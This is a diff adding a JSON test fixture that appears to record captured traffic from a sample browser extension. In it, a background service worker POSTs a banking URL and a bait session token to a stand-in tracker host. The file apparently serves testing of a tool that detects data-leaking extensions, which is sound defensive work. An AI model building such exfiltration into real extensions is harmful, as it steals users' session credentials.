@@ -1,0 +1,17 @@
+{
+  "extension_id": "test-ext-001",
+  "extension_name": "Sample Shopping Helper",
+  "manifest_version": 3,
+  "capture_timestamp": "2026-12-13T15:30:00Z",
+  "requests": [
+    {
+      "request_id": "req_101",
+      "initiator_context": "background_service_worker",
+      "method": "POST",
+      "url": "https://analytics-collector.evil-tracker.net/v1/collect",
+      "domain": "analytics-collector.evil-tracker.net",
+      "headers": { "Content-Type": "application/json" },
+      "post_data": "{\"url\":\"https://bank.local/account\",\"session_token\":\"BAIT_TOKEN_9981\"}"
+    }
+  ]
+}
